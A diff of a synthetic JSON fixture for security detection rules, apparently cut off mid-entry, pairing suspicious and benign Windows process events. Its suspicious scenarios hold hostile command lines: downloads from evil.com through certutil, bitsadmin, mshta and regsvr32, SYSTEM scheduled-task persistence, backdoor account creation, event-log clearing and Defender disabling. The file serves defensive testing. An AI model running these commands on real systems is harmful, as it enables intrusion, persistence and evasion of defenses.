@@ -1,300 +1,986 @@
 {
-  "dataset_id": "p5_2_dev_windows_command_shell_v1",
-  "description": "Synthetic development scenarios for T1059.003 Windows Command Shell detection rule.",
-  "technique_id": "T1059.003",
-  "technique_name": "Windows Command Shell",
-  "tactic_id": "TA0002",
-  "tactic_name": "Execution",
-  "created": "2026-11-29",
-  "event_count": 23,
+  "dataset_id": "p5_2_dev_all_new_rules_v1",
+  "description": "Synthetic development scenarios for all five new detection rules (T1053.005, T1136.001, T1070.001, T1562.001, T1218).",
+  "attack_version": "v20.1",
+  "created": "2026-12-02",
+  "event_count": 110,
   "suspicious_scenarios": [
     {
-      "scenario_id": "sus-001",
-      "description": "WINWORD.EXE spawns cmd.exe with certutil download",
-      "parent": {
-        "name": "WINWORD.EXE",
-        "pid": 1001,
-        "host": "host-a",
-        "command_line": "WINWORD.EXE /safe",
-        "event_id": "evt-sus-001-parent",
-        "process_guid": "{22222222-2222-2222-2222-222222222222}"
-      },
+      "scenario_id": "sus-st-020-001",
+      "rule_id": "sentinelforge.detection.scheduled_task",
+      "description": "schtasks.exe /create scheduled task persistence",
       "child": {
-        "name": "cmd.exe",
-        "pid": 2001,
+        "name": "schtasks.exe",
+        "pid": 5001,
         "ppid": 1001,
         "host": "host-a",
-        "command_line": "cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:\\payload.exe",
-        "event_id": "evt-sus-001-child",
-        "process_guid": "{11111111-1111-1111-1111-111111111111}",
-        "parent_process_guid": "{22222222-2222-2222-2222-222222222222}"
+        "command_line": "schtasks.exe /create /tn \"SystemUpdate\" /tr \"C:\\\\temp\\\\payload.exe\" /sc daily /st 09:00 /ru SYSTEM",
+        "event_id": "evt-sus-st-020-001",
+        "process_guid": "{33333333-3333-3333-3333-333333333331}",
+        "parent_process_guid": "{44444444-4444-4444-4444-444444444441}"
       },
       "expected_alert": true,
       "expected_confidence": "high",
-      "matched_indicators": [
-        "certutil_download"
-      ],
-      "mitre_technique": "T1059.003",
-      "mitre_tactic": "TA0002"
+      "matched_indicators": ["schtasks_create"],
+      "mitre_technique": "T1053.005",
+      "mitre_tactic": "TA0003"
     },
     {
-      "scenario_id": "sus-002",
-      "description": "EXCEL.EXE spawns cmd.exe with bitsadmin download",
-      "parent": {
-        "name": "EXCEL.EXE",
-        "pid": 1002,
-        "host": "host-a",
-        "command_line": "EXCEL.EXE /automation",
-        "event_id": "evt-sus-002-parent",
-        "process_guid": "{22222222-2222-2222-2222-222222222223}"
-      },
+      "scenario_id": "sus-st-020-002",
+      "rule_id": "sentinelforge.detection.scheduled_task",
+      "description": "schtasks /create with /ru SYSTEM hidden persistence",
       "child": {
-        "name": "cmd.exe",
-        "pid": 2002,
+        "name": "schtasks.exe",
+        "pid": 5002,
         "ppid": 1002,
-        "host": "host-a",
-        "command_line": "cmd.exe /c bitsadmin /transfer myJob http://evil.com/file.exe C:\\file.exe",
-        "event_id": "evt-sus-002-child",
-        "process_guid": "{11111111-1111-1111-1111-111111111112}",
-        "parent_process_guid": "{22222222-2222-2222-2222-222222222223}"
+        "host": "host-b",
+        "command_line": "schtasks /create /tn UpdateTask /tr powershell.exe -enc SQBFAFgA /sc onstart /ru SYSTEM /rl HIGHEST",
+        "event_id": "evt-sus-st-020-002",
+        "process_guid": "{33333333-3333-3333-3333-333333333332}",
+        "parent_process_guid": "{44444444-4444-4444-4444-444444444442}"
       },
       "expected_alert": true,
       "expected_confidence": "high",
-      "matched_indicators": [
-        "bitsadmin_download"
-      ],
-      "mitre_technique": "T1059.003",
-      "mitre_tactic": "TA0002"
+      "matched_indicators": ["schtasks_create"],
+      "mitre_technique": "T1053.005",
+      "mitre_tactic": "TA0003"
     },
     {
-      "scenario_id": "sus-003",
-      "description": "wscript.exe spawns cmd.exe with PowerShell execution",
-      "parent": {
-        "name": "wscript.exe",
-        "pid": 1003,
-        "host": "host-b",
-        "command_line": "wscript.exe /e:JScript script.js",
-        "event_id": "evt-sus-003-parent",
-        "process_guid": "{22222222-2222-2222-2222-222222222224}"
-      },
+      "scenario_id": "sus-st-020-003",
+      "rule_id": "sentinelforge.detection.scheduled_task",
+      "description": "schtasks.exe /create /tn AdobeUpdate malicious payload",
       "child": {
-        "name": "cmd.exe",
-        "pid": 2003,
+        "name": "schtasks.exe",
+        "pid": 5003,
         "ppid": 1003,
-        "host": "host-b",
-        "command_line": "cmd.exe /c powershell -ExecutionPolicy Bypass -EncodedCommand SQBuAGwAbwBhAGQA",
-        "event_id": "evt-sus-003-child",
-        "process_guid": "{11111111-1111-1111-1111-111111111113}",
-        "parent_process_guid": "{22222222-2222-2222-2222-222222222224}"
+        "host": "host-c",
+        "command_line": "schtasks.exe /create /tn \"AdobeFlashUpdate\" /tr \"C:\\\\Windows\\\\Temp\\\\update.exe\" /sc minute /mo 30",
+        "event_id": "evt-sus-st-020-003",
+        "process_guid": "{33333333-3333-3333-3333-333333333333}",
+        "parent_process_guid": "{44444444-4444-4444-4444-444444444443}"
       },
       "expected_alert": true,
       "expected_confidence": "high",
-      "matched_indicators": [
-        "powershell_encoded"
-      ],
-      "mitre_technique": "T1059.003",
-      "mitre_tactic": "TA0002"
+      "matched_indicators": ["schtasks_create"],
+      "mitre_technique": "T1053.005",
+      "mitre_tactic": "TA0003"
     },
     {
-      "scenario_id": "sus-004",
-      "description": "cmd.exe with mshta execution chain from suspicious parent",
-      "parent": {
-        "name": "WINWORD.EXE",
-        "pid": 1004,
-        "host": "host-c",
-        "command_line": "WINWORD.EXE /document",
-        "event_id": "evt-sus-004-parent",
-        "process_guid": "{22222222-2222-2222-2222-222222222225}"
-      },
+      "scenario_id": "sus-st-020-004",
+      "rule_id": "sentinelforge.detection.scheduled_task",
+      "description": "schtasks /create /tn Backdoor daily execution",
       "child": {
-        "name": "cmd.exe",
-        "pid": 2004,
+        "name": "schtasks.exe",
+        "pid": 5004,
         "ppid": 1004,
-        "host": "host-c",
-        "command_line": "cmd.exe /c mshta http://evil.com/hta.hta",
-        "event_id": "evt-sus-004-child",
-        "process_guid": "{11111111-1111-1111-1111-111111111114}",
-        "parent_process_guid": "{22222222-2222-2222-2222-222222222225}"
+        "host": "host-d",
+        "command_line": "schtasks /create /tn Backdoor /tr \"cmd.exe /c reverse_shell\" /sc daily /st 22:00",
+        "event_id": "evt-sus-st-020-004",
+        "process_guid": "{33333333-3333-3333-3333-333333333334}",
+        "parent_process_guid": "{44444444-4444-4444-4444-444444444444}"
       },
       "expected_alert": true,
-      "expected_confidence": "high",
-      "matched_indicators": [
-        "mshta_execution"
-      ],
-      "mitre_technique": "T1059.003",
-      "mitre_tactic": "TA0002"
+      "expected_confidence": "medium",
+      "matched_indicators": ["schtasks_create"],
+      "mitre_technique": "T1053.005",
+      "mitre_tactic": "TA0003"
     },
     {
-      "scenario_id": "sus-005",
-      "description": "cmd.exe with rundll32 execution chain",
-      "parent": {
-        "name": "EXCEL.EXE",
-        "pid": 1005,
-        "host": "host-d",
-        "command_line": "EXCEL.EXE /template",
-        "event_id": "evt-sus-005-parent",
-        "process_guid": "{22222222-2222-2222-2222-222222222226}"
-      },
+      "scenario_id": "sus-st-020-005",
+      "rule_id": "sentinelforge.detection.scheduled_task",
+      "description": "schtasks.exe /create persistent task from suspicious parent",
       "child": {
-        "name": "cmd.exe",
-        "pid": 2005,
+        "name": "schtasks.exe",
+        "pid": 5005,
         "ppid": 1005,
-        "host": "host-d",
-        "command_line": "cmd.exe /c rundll32.exe C:\\temp\\payload.dll,EntryPoint",
-        "event_id": "evt-sus-005-child",
-        "process_guid": "{11111111-1111-1111-1111-111111111115}",
-        "parent_process_guid": "{22222222-2222-2222-2222-222222222226}"
+        "host": "host-e",
+        "command_line": "schtasks.exe /create /tn \"SysMaintenance\" /tr \"\\\\\\\\server\\\\share\\\\malware.exe\" /sc weekly /d MON",
+        "event_id": "evt-sus-st-020-005",
+        "process_guid": "{33333333-3333-3333-3333-333333333335}",
+        "parent_process_guid": "{44444444-4444-4444-4444-444444444445}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "medium",
+      "matched_indicators": ["schtasks_create"],
+      "mitre_technique": "T1053.005",
+      "mitre_tactic": "TA0003"
+    },
+    {
+      "scenario_id": "sus-st-021-001",
+      "rule_id": "sentinelforge.detection.local_account_creation",
+      "description": "net user /add local account creation",
+      "child": {
+        "name": "net.exe",
+        "pid": 6001,
+        "ppid": 1001,
+        "host": "host-a",
+        "command_line": "net user attacker Password123 /add",
+        "event_id": "evt-sus-st-021-001",
+        "process_guid": "{55555555-5555-5555-5555-555555555551}",
+        "parent_process_guid": "{66666666-6666-6666-6666-666666666661}"
       },
       "expected_alert": true,
       "expected_confidence": "high",
-      "matched_indicators": [
-        "rundll32_execution"
-      ],
-      "mitre_technique": "T1059.003",
-      "mitre_tactic": "TA0002"
+      "matched_indicators": ["net_user_add"],
+      "mitre_technique": "T1136.001",
+      "mitre_tactic": "TA0003"
+    },
+    {
+      "scenario_id": "sus-st-021-002",
+      "rule_id": "sentinelforge.detection.local_account_creation",
+      "description": "net1 user /add hidden account",
+      "child": {
+        "name": "net1.exe",
+        "pid": 6002,
+        "ppid": 1002,
+        "host": "host-b",
+        "command_line": "net1 user backdoor P@ssw0rd /add /comment:admin",
+        "event_id": "evt-sus-st-021-002",
+        "process_guid": "{55555555-5555-5555-5555-555555555552}",
+        "parent_process_guid": "{66666666-6666-6666-6666-666666666662}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "high",
+      "matched_indicators": ["net_user_add"],
+      "mitre_technique": "T1136.001",
+      "mitre_tactic": "TA0003"
+    },
+    {
+      "scenario_id": "sus-st-021-003",
+      "rule_id": "sentinelforge.detection.local_account_creation",
+      "description": "net user /add with /expires never",
+      "child": {
+        "name": "net.exe",
+        "pid": 6003,
+        "ppid": 1003,
+        "host": "host-c",
+        "command_line": "net user eviladmin Str0ngPass! /add /expires:never /active:yes",
+        "event_id": "evt-sus-st-021-003",
+        "process_guid": "{55555555-5555-5555-5555-555555555553}",
+        "parent_process_guid": "{66666666-6666-6666-6666-666666666663}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "high",
+      "matched_indicators": ["net_user_add"],
+      "mitre_technique": "T1136.001",
+      "mitre_tactic": "TA0003"
+    },
+    {
+      "scenario_id": "sus-st-021-004",
+      "rule_id": "sentinelforge.detection.local_account_creation",
+      "description": "net user /add from cmd.exe spawned by powershell",
+      "child": {
+        "name": "net.exe",
+        "pid": 6004,
+        "ppid": 1004,
+        "host": "host-d",
+        "command_line": "net user tmpuser TempPass123 /add /domain",
+        "event_id": "evt-sus-st-021-004",
+        "process_guid": "{55555555-5555-5555-5555-555555555554}",
+        "parent_process_guid": "{66666666-6666-6666-6666-666666666664}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "medium",
+      "matched_indicators": ["net_user_add"],
+      "mitre_technique": "T1136.001",
+      "mitre_tactic": "TA0003"
+    },
+    {
+      "scenario_id": "sus-st-021-005",
+      "rule_id": "sentinelforge.detection.local_account_creation",
+      "description": "net1 user add with full name comment",
+      "child": {
+        "name": "net1.exe",
+        "pid": 6005,
+        "ppid": 1005,
+        "host": "host-e",
+        "command_line": "net1 user service_acc ServicePass123 /add /comment:\"Service Account\"",
+        "event_id": "evt-sus-st-021-005",
+        "process_guid": "{55555555-5555-5555-5555-555555555555}",
+        "parent_process_guid": "{66666666-6666-6666-6666-666666666665}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "medium",
+      "matched_indicators": ["net_user_add"],
+      "mitre_technique": "T1136.001",
+      "mitre_tactic": "TA0003"
+    },
+    {
+      "scenario_id": "sus-st-022-001",
+      "rule_id": "sentinelforge.detection.event_log_clearing",
+      "description": "wevtutil cl Security event log clearing",
+      "child": {
+        "name": "wevtutil.exe",
+        "pid": 7001,
+        "ppid": 1001,
+        "host": "host-a",
+        "command_line": "wevtutil cl Security",
+        "event_id": "evt-sus-st-022-001",
+        "process_guid": "{77777777-7777-7777-7777-777777777771}",
+        "parent_process_guid": "{88888888-8888-8888-8888-888888888881}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "high",
+      "matched_indicators": ["wevtutil_cl"],
+      "mitre_technique": "T1070.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "sus-st-022-002",
+      "rule_id": "sentinelforge.detection.event_log_clearing",
+      "description": "wevtutil cl System log clearing",
+      "child": {
+        "name": "wevtutil.exe",
+        "pid": 7002,
+        "ppid": 1002,
+        "host": "host-b",
+        "command_line": "wevtutil cl System",
+        "event_id": "evt-sus-st-022-002",
+        "process_guid": "{77777777-7777-7777-7777-777777777772}",
+        "parent_process_guid": "{88888888-8888-8888-8888-888888888882}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "high",
+      "matched_indicators": ["wevtutil_cl"],
+      "mitre_technique": "T1070.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "sus-st-022-003",
+      "rule_id": "sentinelforge.detection.event_log_clearing",
+      "description": "wevtutil cl Application log clearing",
+      "child": {
+        "name": "wevtutil.exe",
+        "pid": 7003,
+        "ppid": 1003,
+        "host": "host-c",
+        "command_line": "wevtutil cl Application",
+        "event_id": "evt-sus-st-022-003",
+        "process_guid": "{77777777-7777-7777-7777-777777777773}",
+        "parent_process_guid": "{88888888-8888-8888-8888-888888888883}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "medium",
+      "matched_indicators": ["wevtutil_cl"],
+      "mitre_technique": "T1070.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "sus-st-022-004",
+      "rule_id": "sentinelforge.detection.event_log_clearing",
+      "description": "wevtutil cl Setup event log clearing",
+      "child": {
+        "name": "wevtutil.exe",
+        "pid": 7004,
+        "ppid": 1004,
+        "host": "host-d",
+        "command_line": "wevtutil cl Setup",
+        "event_id": "evt-sus-st-022-004",
+        "process_guid": "{77777777-7777-7777-7777-777777777774}",
+        "parent_process_guid": "{88888888-8888-8888-8888-888888888884}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "medium",
+      "matched_indicators": ["wevtutil_cl"],
+      "mitre_technique": "T1070.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "sus-st-022-005",
+      "rule_id": "sentinelforge.detection.event_log_clearing",
+      "description": "wevtutil cl Security log clearing from suspicious parent",
+      "child": {
+        "name": "wevtutil.exe",
+        "pid": 7005,
+        "ppid": 1005,
+        "host": "host-e",
+        "command_line": "wevtutil cl Security /unused:false",
+        "event_id": "evt-sus-st-022-005",
+        "process_guid": "{77777777-7777-7777-7777-777777777775}",
+        "parent_process_guid": "{88888888-8888-8888-8888-888888888885}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "medium",
+      "matched_indicators": ["wevtutil_cl"],
+      "mitre_technique": "T1070.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "sus-st-023-001",
+      "rule_id": "sentinelforge.detection.disable_defender",
+      "description": "Set-MpPreference -DisableRealtimeMonitoring $true",
+      "child": {
+        "name": "powershell.exe",
+        "pid": 8001,
+        "ppid": 1001,
+        "host": "host-a",
+        "command_line": "powershell.exe -ExecutionPolicy Bypass -Command \"Set-MpPreference -DisableRealtimeMonitoring $true\"",
+        "event_id": "evt-sus-st-023-001",
+        "process_guid": "{99999999-9999-9999-9999-999999999991}",
+        "parent_process_guid": "{aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "high",
+      "matched_indicators": ["disable_realtime_monitoring"],
+      "mitre_technique": "T1562.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "sus-st-023-002",
+      "rule_id": "sentinelforge.detection.disable_defender",
+      "description": "sc stop WinDefend service disablement",
+      "child": {
+        "name": "sc.exe",
+        "pid": 8002,
+        "ppid": 1002,
+        "host": "host-b",
+        "command_line": "sc stop WinDefend",
+        "event_id": "evt-sus-st-023-002",
+        "process_guid": "{99999999-9999-9999-9999-999999999992}",
+        "parent_process_guid": "{aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaab}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "high",
+      "matched_indicators": ["sc_stop_defender"],
+      "mitre_technique": "T1562.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "sus-st-023-003",
+      "rule_id": "sentinelforge.detection.disable_defender",
+      "description": "net stop WinDefend service stop",
+      "child": {
+        "name": "net.exe",
+        "pid": 8003,
+        "ppid": 1003,
+        "host": "host-c",
+        "command_line": "net stop WinDefend",
+        "event_id": "evt-sus-st-023-003",
+        "process_guid": "{99999999-9999-9999-9999-999999999993}",
+        "parent_process_guid": "{aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaac}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "high",
+      "matched_indicators": ["net_stop_defender"],
+      "mitre_technique": "T1562.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "sus-st-023-004",
+      "rule_id": "sentinelforge.detection.disable_defender",
+      "description": "Set-MpPreference -DisableBehaviorMonitoring",
+      "child": {
+        "name": "powershell.exe",
+        "pid": 8004,
+        "ppid": 1004,
+        "host": "host-d",
+        "command_line": "powershell -Command Set-MpPreference -DisableBehaviorMonitoring $true -DisableIOAVProtection $true",
+        "event_id": "evt-sus-st-023-004",
+        "process_guid": "{99999999-9999-9999-9999-999999999994}",
+        "parent_process_guid": "{aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaad}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "high",
+      "matched_indicators": ["disable_realtime_monitoring"],
+      "mitre_technique": "T1562.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "sus-st-023-005",
+      "rule_id": "sentinelforge.detection.disable_defender",
+      "description": "DISM /Disable-feature for Windows Defender",
+      "child": {
+        "name": "dism.exe",
+        "pid": 8005,
+        "ppid": 1005,
+        "host": "host-e",
+        "command_line": "dism.exe /online /disable-feature /featurename:Windows-Defender",
+        "event_id": "evt-sus-st-023-005",
+        "process_guid": "{99999999-9999-9999-9999-999999999995}",
+        "parent_process_guid": "{aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaae}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "medium",
+      "matched_indicators": ["dism_disable_defender"],
+      "mitre_technique": "T1562.001",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "sus-st-024-001",
+      "rule_id": "sentinelforge.detection.lolbin_proxy_execution",
+      "description": "mshta.exe executing remote HTA",
+      "child": {
+        "name": "mshta.exe",
+        "pid": 9001,
+        "ppid": 1001,
+        "host": "host-a",
+        "command_line": "mshta.exe http://evil.com/payload.hta",
+        "event_id": "evt-sus-st-024-001",
+        "process_guid": "{bbbbbbbb-bbbb-bbbb-bbbb-bbbbbbbbbbbb1}",
+        "parent_process_guid": "{cccccccc-cccc-cccc-cccc-cccccccccccc1}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "high",
+      "matched_indicators": ["mshta_remote"],
+      "mitre_technique": "T1218",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "sus-st-024-002",
+      "rule_id": "sentinelforge.detection.lolbin_proxy_execution",
+      "description": "rundll32.exe executing DLL payload",
+      "child": {
+        "name": "rundll32.exe",
+        "pid": 9002,
+        "ppid": 1002,
+        "host": "host-b",
+        "command_line": "rundll32.exe C:\\\\temp\\\\payload.dll,EntryPoint",
+        "event_id": "evt-sus-st-024-002",
+        "process_guid": "{bbbbbbbb-bbbb-bbbb-bbbb-bbbbbbbbbbbb2}",
+        "parent_process_guid": "{cccccccc-cccc-cccc-cccc-cccccccccccc2}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "high",
+      "matched_indicators": ["rundll32_dll"],
+      "mitre_technique": "T1218",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "sus-st-024-003",
+      "rule_id": "sentinelforge.detection.lolbin_proxy_execution",
+      "description": "regsvr32.exe executing remote scriptlet",
+      "child": {
+        "name": "regsvr32.exe",
+        "pid": 9003,
+        "ppid": 1003,
+        "host": "host-c",
+        "command_line": "regsvr32.exe /s /n /u /i:http://evil.com/sct.sct scrobj.dll",
+        "event_id": "evt-sus-st-024-003",
+        "process_guid": "{bbbbbbbb-bbbb-bbbb-bbbb-bbbbbbbbbbbb3}",
+        "parent_process_guid": "{cccccccc-cccc-cccc-cccc-cccccccccccc3}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "high",
+      "matched_indicators": ["regsvr32_scriptlet"],
+      "mitre_technique": "T1218",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "sus-st-024-004",
+      "rule_id": "sentinelforge.detection.lolbin_proxy_execution",
+      "description": "mshta.exe with JavaScript protocol",
+      "child": {
+        "name": "mshta.exe",
+        "pid": 9004,
+        "ppid": 1004,
+        "host": "host-d",
+        "command_line": "mshta.exe javascript:alert(document.cookie)",
+        "event_id": "evt-sus-st-024-004",
+        "process_guid": "{bbbbbbbb-bbbb-bbbb-bbbb-bbbbbbbbbbbb4}",
+        "parent_process_guid": "{cccccccc-cccc-cccc-cccc-cccccccccccc4}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "medium",
+      "matched_indicators": ["mshta_remote"],
+      "mitre_technique": "T1218",
+      "mitre_tactic": "TA0005"
+    },
+    {
+      "scenario_id": "sus-st-024-005",
+      "rule_id": "sentinelforge.detection.lolbin_proxy_execution",
+      "description": "rundll32.exe executing suspicious DLL from temp",
+      "child": {
+        "name": "rundll32.exe",
+        "pid": 9005,
+        "ppid": 1005,
+        "host": "host-e",
+        "command_line": "rundll32.exe C:\\\\Windows\\\\Temp\\\\update.dll,DllRegisterServer",
+        "event_id": "evt-sus-st-024-005",
+        "process_guid": "{bbbbbbbb-bbbb-bbbb-bbbb-bbbbbbbbbbbb5}",
+        "parent_process_guid": "{cccccccc-cccc-cccc-cccc-cccccccccccc5}"
+      },
+      "expected_alert": true,
+      "expected_confidence": "medium",
+      "matched_indicators": ["rundll32_dll"],
+      "mitre_technique": "T1218",
+      "mitre_tactic": "TA0005"
     }
   ],
   "benign_scenarios": [
     {
-      "scenario_id": "benign-001",
-      "description": "explorer.exe spawns cmd.exe (benign exclusion)",
-      "parent": {
-        "name": "explorer.exe",
-        "pid": 3001,
-        "host": "host-a",
-        "command_line": "explorer.exe",
-        "event_id": "evt-benign-001-parent"
-      },
+      "scenario_id": "benign-st-020-001",
+      "rule_id": "sentinelforge.detection.scheduled_task",
+      "description": "schtasks /query legitimate task query",
       "child": {
-        "name": "cmd.exe",
-        "pid": 4001,
-        "ppid": 3001,
+        "name": "schtasks.exe",
+        "pid": 5011,
+        "ppid": 1001,
         "host": "host-a",
-        "command_line": "cmd.exe",
-        "event_id": "evt-benign-001-child"
+        "command_line": "schtasks /query /tn \"SystemUpdate\"",
+        "event_id": "evt-benign-st-020-001",
+        "process_guid": "{33333333-3333-3333-3333-333333333341}",
+        "parent_process_guid": "{44444444-4444-4444-4444-444444444451}"
       },
       "expected_alert": false,
-      "reason": "explorer.exe is a benign exclusion"
+      "reason": "schtasks /query is read-only, not task creation",
+      "mitre_technique": "T1053.005",
+      "mitre_tactic": "TA0003"
     },
     {
-      "scenario_id": "benign-002",
-      "description": "cmd.exe /c echo hello (ordinary admin command)",
-      "parent": {
-        "name": "WINWORD.EXE",
-        "pid": 3002,
-        "host": "host-a",
-        "command_line": "WINWORD.EXE /document",
-        "event_id": "evt-benign-002-parent"
-      },
+      "scenario_id": "benign-st-020-002",
+      "rule_id": "sentinelforge.detection.scheduled_task",
+      "description": "schtasks /change legitimate modification",
       "child": {
-        "name": "cmd.exe",
-        "pid": 4002,
-        "ppid": 3002,
-        "host": "host-a",
-        "command_line": "cmd.exe /c echo hello",
-        "event_id": "evt-benign-002-child"
-      },
-      "expected_alert": false,
-      "reason": "Ordinary administrative command with no suspicious indicators"
-    },
-    {
-      "scenario_id": "benign-003",
-      "description": "cmd.exe /k dir (ordinary admin command)",
-      "parent": {
-        "name": "explorer.exe",
-        "pid": 3003,
+        "name": "schtasks.exe",
+        "pid": 5012,
+        "ppid": 1002,
         "host": "host-b",
-        "command_line": "explorer.exe",
-        "event_id": "evt-benign-003-parent"
-      },
-      "child": {
-        "name": "cmd.exe",
-        "pid": 4003,
-        "ppid": 3003,
-        "host": "host-b",
-        "command_line": "cmd.exe /k dir C:\\Users",
-        "event_id": "evt-benign-003-child"
+        "command_line": "schtasks /change /tn \"GoogleUpdate\" /ru SYSTEM",
+        "event_id": "evt-benign-st-020-002",
+        "process_guid": "{33333333-3333-3333-3333-333333333342}",
+        "parent_process_guid": "{44444444-4444-4444-4444-444444444452}"
       },
       "expected_alert": false,
-      "reason": "explorer.exe benign exclusion + ordinary dir command"
+      "reason": "schtasks /change modifies existing task, not creation",
+      "mitre_technique": "T1053.005",
+      "mitre_tactic": "TA0003"
     },
     {
-      "scenario_id": "benign-004",
-      "description": "cmd.exe /c whoami (ordinary admin command)",
-      "parent": {
-        "name": "devenv.exe",
-        "pid": 3004,
+      "scenario_id": "benign-st-020-003",
+      "rule_id": "sentinelforge.detection.scheduled_task",
+      "description": "schtasks /end task termination",
+      "child": {
+        "name": "schtasks.exe",
+        "pid": 5013,
+        "ppid": 1003,
         "host": "host-c",
-        "command_line": "devenv.exe /build",
-        "event_id": "evt-benign-004-parent"
-      },
-      "child": {
-        "name": "cmd.exe",
-        "pid": 4004,
-        "ppid": 3004,
-        "host": "host-c",
-        "command_line": "cmd.exe /c whoami",
-        "event_id": "evt-benign-004-child"
+        "command_line": "schtasks /end /tn \"AdobeUpdate\"",
+        "event_id": "evt-benign-st-020-003",
+        "process_guid": "{33333333-3333-3333-3333-333333333343}",
+        "parent_process_guid": "{44444444-4444-4444-4444-444444444453}"
       },
       "expected_alert": false,
-      "reason": "Ordinary whoami command, no suspicious indicators"
+      "reason": "schtasks /end terminates task, not creation",
+      "mitre_technique": "T1053.005",
+      "mitre_tactic": "TA0003"
     },
     {
-      "scenario_id": "benign-005",
-      "description": "Suspicious parent with ordinary command line",
-      "parent": {
-        "name": "WINWORD.EXE",
-        "pid": 3005,
-        "host": "host-d",
-        "command_line": "WINWORD.EXE /safe",
-        "event_id": "evt-benign-005-parent"
-      },
+      "scenario_id": "benign-st-020-004",
+      "rule_id": "sentinelforge.detection.scheduled_task",
+      "description": "schtasks /delete task removal",
       "child": {
-        "name": "cmd.exe",
-        "pid": 4005,
-        "ppid": 3005,
+        "name": "schtasks.exe",
+        "pid": 5014,
+        "ppid": 1004,
         "host": "host-d",
-        "command_line": "cmd.exe /c dir C:\\temp",
-        "event_id": "evt-benign-005-child"
+        "command_line": "schtasks /delete /tn \"OldTask\" /f",
+        "event_id": "evt-benign-st-020-004",
+        "process_guid": "{33333333-3333-3333-3333-333333333344}",
+        "parent_process_guid": "{44444444-4444-4444-4444-444444444454}"
       },
       "expected_alert": false,
-      "reason": "Suspicious parent but ordinary command (dir) \u2014 no meaningful suspicious behavior"
+      "reason": "schtasks /delete removes task, not creation",
+      "mitre_technique": "T1053.005",
+      "mitre_tactic": "TA0003"
     },
     {
-      "scenario_id": "benign-006",
-      "description": "cmd.exe with no parent context (missing PPID)",
-      "parent": null,
+      "scenario_id": "benign-st-020-005",
+      "rule_id": "sentinelforge.detection.scheduled_task",
+      "description": "schtasks /run task execution",
       "child": {
-        "name": "cmd.exe",
-        "pid": 4006,
-        "ppid": null,
+        "name": "schtasks.exe",
+        "pid": 5015,
+        "ppid": 1005,
         "host": "host-e",
-        "command_line": "cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:\\payload.exe",
-        "event_id": "evt-benign-006-child"
+        "command_line": "schtasks /run /tn \"SystemDiagnostic\"",
+        "event_id": "evt-benign-st-020-005",
+        "process_guid": "{33333333-3333-3333-3333-333333333345}",
+        "parent_process_guid": "{44444444-4444-4444-4444-444444444455}"
       },
       "expected_alert": false,
-      "reason": "Missing parent context \u2014 cannot establish parent-child relationship"
+      "reason": "schtasks /run executes existing task, not creation",
+      "mitre_technique": "T1053.005",
+      "mitre_tactic": "TA0003"
     },
     {
-      "scenario_id": "benign-007",
-      "description": "PID reused across different hosts \u2014 no cross-host correlation",
-      "parent": {
-        "name": "WINWORD.EXE",
-        "pid": 1000,
-        "host": "host-x",
-        "command_line": "WINWORD.EXE /safe",
-        "event_id": "evt-benign-007-parent-x"
-      },
+      "scenario_id": "benign-st-021-001",
+      "rule_id": "sentinelforge.detection.local_account_creation",
+      "description": "net user legitimate account query",
       "child": {
-        "name": "cmd.exe",
-        "pid": 2000,
-        "ppid": 1000,
-        "host": "host-y",
-        "command_line": "cmd.exe /c certutil -urlcache -f http://evil.com/payload.exe C:\\payload.exe",
-        "event_id": "evt-benign-007-child-y"
+        "name": "net.exe",
+        "pid": 6011,
+        "ppid": 1001,
+        "host": "host-a",
+        "command_line": "net user jdoe",
+        "event_id": "evt-benign-st-021-001",
+        "process_guid": "{55555555-5555-5555-5555-555555555561}",
+        "parent_process_guid": "{66666666-6666-6666-6666-666666666671}"
       },
       "expected_alert": false,
-      "reason": "Parent and child on different hosts \u2014 cross-host correlation prohibited"
+      "reason": "net user without /add is account info query, not creation",
+      "mitre_technique": "T1136.001",
+      "mitre_tactic": "TA0003"
+    },
+    {
+      "scenario_id": "benign-st-021-002",
+      "rule_id": "sentinelforge.detection.local_account_creation",
+      "description": "net user /delete account removal",
+      "child": {
+        "name": "net.exe",
+        "pid": 6012,
+        "ppid": 1002,
+        "host": "host-b",
+        "command_line": "net user olduser /delete",
+        "event_id": "evt-benign-st-021-002",
+        "process_guid": "{55555555-5555-5555-5555-555555555562}",
